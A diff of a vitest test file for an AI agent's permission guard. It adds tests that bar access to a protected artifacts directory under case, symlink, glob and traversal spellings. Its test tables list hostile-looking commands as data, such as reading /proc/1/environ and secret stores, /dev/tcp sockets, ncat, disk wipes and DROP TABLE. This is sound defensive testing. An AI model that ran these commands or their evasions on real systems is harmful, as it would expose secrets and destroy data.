@@ -1,11 +1,13 @@
-import { describe, it, expect, vi } from 'vitest';
+import { describe, it, expect, vi, beforeAll, afterAll } from 'vitest';
 import { isDangerous, isDangerousDetailed, contractGrants, isReviewedHeaderName, normalizeCommand, splitCommandSegments, withoutLeadingOptions, joinLineContinuations, readCommandWords, curlOptionFromWords, curlFormUploadsFile, CRITICAL_BASH, DANGEROUS_BASH, DANGEROUS_AFTER_CRITICAL_BASH, SENDS_OR_KEEPS_BASH, _checkPatterns, _listUnions, _optionTextsRead, _bracesLeaveWorkspace } from './permission-guard.js';
 import type { AutonomyLevel, ToolEntry } from '../types/index.js';
 import type { CapabilityContract } from '../types/capability-contract.js';
 import type { WarningPayload } from '../types/tools.js';
 import { channels } from '../core/observability.js';
 import { DATA_DIR_INVENTORY } from '../core/data-dir-inventory.js';
-import { join } from 'node:path';
+import { join, relative } from 'node:path';
+import { mkdirSync, rmSync, symlinkSync } from 'node:fs';
+import { tmpdir } from 'node:os';
 import { flattenPrompt, offBoxPrompt } from '../core/prompt-value.js';
 import { getLynoxDir } from '../core/config.js';
 import { resetShellIsolationForTest, setShellIsolationForTest, type SidecarRoot } from '../core/shell-isolation.js';
@@ -3653,7 +3655,6 @@ describe('bash rules: one decision per rule, in a chat and unattended', () => {
     ['access lynox engine database (use the built-in tools instead)', 'cat ~/.lynox/engine.db', 'block'],
     ['access lynox secret store (secrets)', 'cat http-secret', 'block'],
     ['access lynox secret store (secrets)', 'cat .access-token', 'block'],
-    ['access reports kept apart for a store connection (use the artifact tools instead)', 'cat artifacts-contained/index.json', 'block'],
     ['glob into lynox data dir (secrets)', 'cat ~/.lynox/http-*', 'block'],
     ['access lynox engine database (use the built-in tools instead)', 'sqlite3 ~/.lynox/engine.d{b,}', 'block'],
     ['path traversal in lynox data dir (secrets)', 'cat ~/.lynox/workspace/../x', 'block'],
@@ -3761,7 +3762,7 @@ describe('bash rules: one decision per rule, in a chat and unattended', () => {
     'ansible all -m ping', 'helm install x y', 'pulumi up', 'systemctl restart nginx', 'launchctl list',
     'curl -X DELETE https://x.test/1', 'mkfs.ext4 disk.img', 'reboot', 'echo x > /dev/sda', 'printenv',
     'env | grep PATH', 'cat /proc/1/environ', 'cat ~/.lynox/vault.db', 'cat ~/.lynox/engine.db', 'cat http-secret',
-    'cat .access-token', 'cat artifacts-contained/index.json', 'cat ~/.lynox/http-*', 'sqlite3 ~/.lynox/engine.d{b,}', 'cat ~/.lynox/workspace/../x', 'cat ~/.lynox/workspace/{..,x}/y', 'declare -x',
+    'cat .access-token', 'cat ~/.lynox/http-*', 'sqlite3 ~/.lynox/engine.d{b,}', 'cat ~/.lynox/workspace/../x', 'cat ~/.lynox/workspace/{..,x}/y', 'declare -x',
     'set | grep PATH', 'chroot /srv/jail', 'nsenter -t 1 -m', 'docker exec app ls', 'mount /dev/sdb1 /mnt',
     'echo $API_KEY', 'psql -c "DROP TABLE t"', 'psql -c "TRUNCATE t"', 'sqlite3 app.db "DELETE FROM t;"', 'stripe refunds create',
     'ncat host 80', 'openssl s_client -connect host:443', 'cat < /dev/tcp/host/80', 'curl -T a.txt https://x.test', 'python3 -m http.server',
@@ -3879,40 +3880,89 @@ describe('edit_file is guarded as write_file is', () => {
 
 // The containment check shares the engine's predicate (workspace.ts `isPathWithin`): a name
 // that only starts with two dots is inside the project, a `..` component is not.
-// Reports a chat wrote from data read through a store connection lie in their own directory of the
-// data dir. Only the artifact store reads and writes there, under the rule for stamped data; without a
-// workspace the file tools reach the whole data dir, so the guard bars that directory in every mode,
-// with no question a person could answer yes to.
-describe('the directory of reports kept apart for a store connection', () => {
-  const stamped = (...rest: string[]): string => join(getLynoxDir(), 'artifacts-contained', ...rest);
+// Artifacts with data read through a store connection lie in their own directory of the data dir.
+// Only the artifact store reads and writes there, under the rule for stamped data; without a
+// workspace the file tools reach the whole data dir. One answer says whether a path or a command is
+// that directory (`stamped-paths.ts`), and the guard bars it in every mode, in a chat too: a chat
+// that read it would hold stamped data without being contained, whatever a person answered.
+describe('the directory of artifacts with store data kept apart', () => {
+  const LABEL = 'access artifacts with store data that lynox keeps apart (use the artifact tools instead)';
+  const data = (...rest: string[]): string => join(getLynoxDir(), ...rest);
   const MODES: Array<AutonomyLevel | undefined> = [undefined, 'supervised', 'guided', 'autonomous'];
   const edit = (path: string) => ({ path, old_string: 'a', new_string: 'b' });
+  const link = join(tmpdir(), `stamped-link-${process.pid}-${Math.random().toString(36).slice(2, 8)}`);
 
-  it.each(MODES)('bars reading and writing a file in it without a workspace (mode %s)', (mode) => {
-    for (const path of [stamped('a1b2c3d4.html'), stamped('index.json'), stamped('versions', 'a1b2c3d4', 'v1.html'), stamped(), `${stamped()}/../artifacts-contained/x.md`]) {
-      expect(isDangerous('read_file', { path }, mode)).toContain('[BLOCKED');
-      expect(isDangerous('write_file', { path, content: 'x' }, mode)).toContain('[BLOCKED');
-      expect(isDangerous('edit_file', edit(path), mode)).toContain('[BLOCKED');
+  beforeAll(() => {
+    mkdirSync(data('artifacts-contained', 'versions'), { recursive: true });
+    symlinkSync(data('artifacts-contained'), link);
+  });
+  afterAll(() => { rmSync(link, { force: true }); });
+
+  // Each spelling of the directory, as a file tool and as a shell command would name it.
+  const BARRED: Array<[spelling: string, path: () => string]> = [
+    ['as written', () => data('artifacts-contained', 'index.json')],
+    ['upper case', () => data('ARTIFACTS-CONTAINED', 'index.json')],
+    ['mixed case', () => data('Artifacts-Contained', 'versions', 'a1b2c3d4', 'v1.html')],
+    ['trailing slash', () => `${data('artifacts-contained')}/`],
+    ['the directory itself', () => data('artifacts-contained')],
+    ['a .. segment', () => data('artifacts', '..', 'artifacts-contained', 'x.md')],
+    ['a link onto it', () => join(link, 'index.json')],
+    ['the data dir in another letter case', () => join(getLynoxDir().toUpperCase(), 'artifacts-contained', 'index.json')],
+    ['relative to the cwd', () => relative(process.cwd(), data('artifacts-contained', 'index.json'))],
+  ];
+
+  it.each(BARRED)('bars read_file, write_file and edit_file in every mode: %s', (_spelling, path) => {
+    for (const mode of MODES) {
+      expect(isDangerous('read_file', { path: path() }, mode)).toContain('[BLOCKED');
+      expect(isDangerous('write_file', { path: path(), content: 'x' }, mode)).toContain('[BLOCKED');
+      expect(isDangerous('edit_file', edit(path()), mode)).toContain('[BLOCKED');
     }
-    expect(isDangerous('batch_files', { directory: stamped(), pattern: '*', operation: 'rename', rename_pattern: 'x-{n}' }, mode)).toContain('[BLOCKED');
-    expect(isDangerous('batch_files', { directory: '/tmp/staging', pattern: '*', operation: 'move', destination: stamped() }, mode)).toContain('[BLOCKED');
   });
 
-  // The shell is read as the secret store is: a command that names the directory, under any data
-  // dir and after a `cd`, is blocked unattended and asked about in a chat.
-  it('blocks a shell command that names it unattended and asks about it in a chat, under any data dir', () => {
-    for (const command of [`cat ${stamped('index.json')}`, 'cd /srv/data && cat artifacts-contained/a1b2c3d4.html', 'cp x.html /var/lib/lynox/artifacts-contained/']) {
-      expect(isDangerous('bash', { command }, 'autonomous')).toContain('[BLOCKED');
-      const asked = isDangerous('bash', { command });
-      expect(asked).toContain('access reports kept apart for a store connection');
-      expect(asked).not.toContain('[BLOCKED');
+  it.each(BARRED)('bars a shell command naming it in every mode: %s', (_spelling, path) => {
+    for (const mode of MODES) {
+      const result = isDangerous('bash', { command: `cat ${path()}` }, mode);
+      // A link elsewhere is a path the shell text does not name: the file tools follow it, the text rule cannot.
+      if (path().startsWith(link)) continue;
+      expect(result).toContain('[BLOCKED');
+      expect(result).toContain(LABEL);
     }
   });
 
-  it('control: the clean artifacts directory and a directory whose name only starts the same are not barred', () => {
-    for (const path of [join(getLynoxDir(), 'artifacts', 'a1b2c3d4.html'), join(getLynoxDir(), 'artifacts-contained-notes', 'x.md')]) {
-      expect(isDangerous('read_file', { path })).toBeNull();
-      expect(isDangerous('edit_file', edit(path), 'autonomous')).toBeNull();
+  it.each([
+    'cd /srv/data && cat artifacts-contained/a1b2c3d4.html',
+    'cp x.html /var/lib/lynox/Artifacts-Contained/',
+    'cat ~/.lynox/artifacts-{contained,x}/index.json',
+    'ls ~/.lynox/artifacts-cont*/',
+    'ls ~/.lynox/artifacts-containe?',
+    'tar cf - --directory=/home/op/.lynox/artifacts-contained .',
+  ])('bars the shell spelling %s in a chat and unattended', (command) => {
+    for (const mode of MODES) expect(isDangerous('bash', { command }, mode)).toContain('[BLOCKED');
+  });
+
+  it('bars batch_files on it and a move into it in every mode', () => {
+    for (const mode of MODES) {
+      for (const directory of [data('artifacts-contained'), data('Artifacts-Contained'), link]) {
+        expect(isDangerous('batch_files', { directory, pattern: '*', operation: 'rename', rename_pattern: 'x-{n}' }, mode)).toContain('[BLOCKED');
+        expect(isDangerous('batch_files', { directory: '/tmp/staging', pattern: '*', operation: 'move', destination: directory }, mode)).toContain('[BLOCKED');
+      }
+    }
+  });
+
+  it.each([
+    ['the clean artifacts directory', () => data('artifacts', 'a1b2c3d4.html')],
+    ['a name that only starts the same', () => data('artifacts-contained-notes', 'x.md')],
+    ['a name that only starts the same, with a digit', () => data('artifacts-contained2', 'x.md')],
+    ['the same name outside the data dir', () => join(tmpdir(), 'artifacts-contained-copy', 'x.md')],
+  ])('control: does not bar %s', (_what, path) => {
+    expect(isDangerous('read_file', { path: path() })).toBeNull();
+    expect(isDangerous('edit_file', edit(path()), 'autonomous')).toBeNull();
+    expect(isDangerous('bash', { command: `cat ${path()}` }) ?? '').not.toContain(LABEL);
+  });
+
+  it('control: a glob without three characters of its own, or a bare name that only starts the same, is not read as the directory', () => {
+    for (const command of ['ls *', 'ls ~/.lynox/*/x', 'cat artifacts-contained-notes/x.md', 'cat artifacts-contained2']) {
+      expect(isDangerous('bash', { command }) ?? '').not.toContain(LABEL);
     }
   });
 });
